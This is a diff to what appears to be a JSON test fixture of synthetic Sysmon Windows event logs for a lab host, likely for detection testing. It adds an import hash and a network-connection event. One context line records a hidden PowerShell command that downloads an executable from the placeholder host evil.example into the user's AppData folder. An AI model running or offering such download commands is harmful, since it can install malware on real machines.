@@ -13,7 +13,7 @@
                     "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
                     "commandLine": "powershell.exe -nop -w hidden -c \\\"iwr http://evil.example/upd.exe -OutFile $env:APPDATA\\\\upd.exe\\\"",
                     "user": "LAB\\\\alice", "logonId": "0x5a3c1",
-                    "hashes": "SHA256=AAAA000000000000000000000000000000000000000000000000000000000001",
+                    "hashes": "SHA256=AAAA000000000000000000000000000000000000000000000000000000000001,IMPHASH=BBBB0000000000000000000000000001",
                     "parentProcessGuid": "{e0e0e0e0-0001-0000-0000-000000000001}", "parentProcessId": "3100",
                     "parentImage": "C:\\\\Windows\\\\explorer.exe", "parentCommandLine": "C:\\\\Windows\\\\Explorer.EXE"}
     }}
@@ -193,6 +193,22 @@
       "eventdata": {"utcTime": "2026-12-15 03:10:00.000",
                     "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
                     "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:20:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1013",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:20:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:20:00.000",
+                    "processGuid": "{ed6eed6e-0001-0000-0000-000000000001}", "processId": "7100",
+                    "image": "C:\\\\Program Files (x86)\\\\Microsoft\\\\Edge\\\\Application\\\\msedge.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50410",
+                    "destinationIp": "203.0.113.5", "destinationPort": "443"}
     }}
   }
 ]
